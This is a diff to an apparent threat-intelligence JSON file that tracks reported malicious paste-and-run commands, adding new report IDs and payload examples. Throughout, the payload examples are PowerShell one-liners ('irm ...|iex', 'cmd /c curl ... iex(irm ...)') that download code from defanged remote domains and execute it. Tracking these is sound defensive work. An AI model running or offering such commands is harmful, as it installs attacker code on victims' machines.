@@ -1,10 +1,10 @@
 [
   {
     "Pattern": "irm <URL>|iex",
-    "DistinctPayloadCount": 30,
-    "ReportCount": 30,
+    "DistinctPayloadCount": 32,
+    "ReportCount": 32,
     "FirstSeen": "2026-12-09T06:04:05.058000+00:00",
-    "LastSeen": "2026-12-09T18:59:55.373000+00:00",
+    "LastSeen": "2026-12-09T20:14:08.915000+00:00",
     "ReportIds": [
       "cmxfq3bxh01fh0omlelt39xzg",
       "cmxfq3w9501hd0oml1vbefpya",
@@ -35,10 +35,13 @@
       "cmxggnehw05ma0omlhbckj5cp",
       "cmxghg2ov069h0oml008gxq42",
       "cmxghn11q06cc0omli5qdcsx2",
-      "cmxght2e506i70oml07ht29kw"
+      "cmxght2e506i70oml07ht29kw",
+      "cmxgk5yf900090omlg9xs2yq4",
+      "cmxgkgj4x00380omlxkokh9f8"
     ],
     "PayloadExamples": [
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=001a|iex",
+      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=07ce|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=1270|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=2974|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=4191|iex",
@@ -58,6 +61,7 @@
       "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=426b|iex",
       "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=452d|iex",
       "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=4fa5|iex",
+      "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=5557|iex",
       "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=67f5|iex",
       "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=6b5e|iex",
       "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=8c97|iex",
@@ -255,9 +259,9 @@
   {
     "Pattern": "cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit",
     "DistinctPayloadCount": 3,
-    "ReportCount": 48,
+    "ReportCount": 49,
     "FirstSeen": "2026-12-02T22:50:15.613000+00:00",
-    "LastSeen": "2026-12-09T18:19:31.529000+00:00",
+    "LastSeen": "2026-12-09T19:34:46.727000+00:00",
     "ReportIds": [
       "cmx6pybg80da70omlovefww27",
       "cmxdfpc5500f00omlsbmkz1wt",
@@ -306,7 +310,8 @@
       "cmxgg4fov04ok0omljesc8557",
       "cmxggc5tk04zp0omlnxhx46xm",
       "cmxggcbip051a0omlk95b9og4",
-      "cmxggd43a052e0omlmst2ggcf"
+      "cmxggd43a052e0omlmst2ggcf",
+      "cmxgj1w3o071r0omlfclbphpf"
     ],
     "PayloadExamples": [
       "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
